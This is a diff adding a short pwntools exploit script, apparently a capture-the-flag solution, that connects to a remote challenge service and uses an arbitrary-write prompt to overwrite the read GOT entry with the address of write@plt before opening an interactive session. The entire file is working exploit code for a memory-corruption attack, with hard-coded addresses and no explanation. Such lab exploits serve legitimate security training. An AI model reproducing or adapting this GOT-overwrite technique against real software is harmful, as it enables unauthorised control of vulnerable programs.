@@ -1,0 +1,12 @@
+from pwn import *
+
+context.arch = 'amd64'
+context.terminal = ['tmux', 'splitw', '-h']
+
+r = remote('edu-ctf.zoolab.org',10004);
+
+read_GOT = 0x404038
+write_plt = 0x401030
+r.sendlineafter('Overwrite addr: ',str(read_GOT))
+r.sendafter('Overwrite 8 bytes value: ',p64(write_plt))
+r.interactive()
